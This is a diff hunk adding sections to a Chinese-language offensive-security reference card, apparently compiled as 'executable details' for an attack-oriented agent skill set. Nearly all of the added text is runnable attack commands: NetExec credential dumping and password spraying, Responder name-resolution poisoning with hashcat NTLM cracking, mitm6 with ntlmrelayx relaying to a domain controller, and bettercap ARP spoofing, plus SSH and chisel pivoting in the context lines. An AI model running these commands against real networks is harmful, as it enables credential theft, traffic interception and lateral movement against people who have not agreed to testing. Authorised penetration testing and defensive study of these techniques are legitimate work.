@@ -268,6 +268,81 @@ $c2.item().Document.Application.ShellExecute("cmd.exe","/c calc.exe","C:\Windows
 
 **多跳（双 pivot）**：`ssh -L 2222:pivot2:22 user@pivot1` 再 `ssh -L 8445:10.10.30.50:445 -p 2222 user@127.0.0.1`；chisel 链在 pivot1 上起 `chisel server --port 9001 --reverse`，pivot2 用 `chisel client pivot1:9001 R:1081:socks` 再叠一层。
 
+### 补充：offensive-netexec 的可执行细节
+
+> 源卡 `hermes-skills/security/offensive-netexec/SKILL.md`（24641 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**LDAP Protocol**
+
+```bash
+nxc ldap <ip> -u user -p pass
+nxc ldap <ip> -u user -p pass -k                        # Kerberos
+nxc ldap <ip> -u user -p pass -k --kdcHost dc01.corp.local
+```
+
+**WinRM Protocol**
+
+```bash
+# Check auth
+nxc winrm <ip> -u user -p pass
+
+# Execute command
+nxc winrm <ip> -u user -p pass -X whoami
+
+# Credential dumping (admin required)
+nxc winrm <ip> -u user -p pass --sam
+nxc winrm <ip> -u user -p pass --lsa
+nxc winrm <ip> -u user -p pass --dpapi   # no admin needed — dumps current user creds
+```
+
+**FTP Protocol**
+
+```bash
+# Auth check / spray
+nxc ftp <ip> -u user -p pass
+nxc ftp <ip> -u ~/users.txt -p ~/passwords.txt
+
+# List files
+nxc ftp <ip> -u user -p pass --ls
+
+# Download / upload
+nxc ftp <ip> -u user -p pass --get-file /remote/file.txt /local/file.txt
+nxc ftp <ip> -u user -p pass --put-file /local/file.txt /remote/file.txt
+```
+
+### 补充：offensive-network-attacks 的可执行细节
+
+> 源卡 `hermes-skills/security/offensive-network-attacks/SKILL.md`（20169 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**LLMNR / NBT-NS / mDNS Poisoning**
+
+```bash
+sudo responder -I eth0 -A                    # analyze mode -- observe without poisoning
+sudo responder -I eth0 -wrf                  # full poisoning: -w WPAD, -r NBT-NS, -f fingerprint
+# Hashes land in /opt/Responder/logs/
+hashcat -m 5600 hashes.txt wordlist.txt -r rules/best64.rule   # NTLMv2
+hashcat -m 5500 hashes.txt wordlist.txt                        # NTLMv1 (weaker)
+```
+
+**IPv6 Attacks**
+
+```bash
+sudo mitm6 -d corp.local -i eth0                                       # terminal 1: DNS takeover
+impacket-ntlmrelayx -6 -t ldaps://dc01.corp.local \
+  --delegate-access -wh attacker-wpad.corp.local                        # terminal 2: relay
+```
+
+**ARP Spoofing**
+
+```bash
+sudo bettercap -iface eth0
+net.probe on                              # discover live hosts
+net.show
+set arp.spoof.targets 10.0.0.50          # single target
+set arp.spoof.fullduplex true            # poison both victim and gateway
+arp.spoof on
+```
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
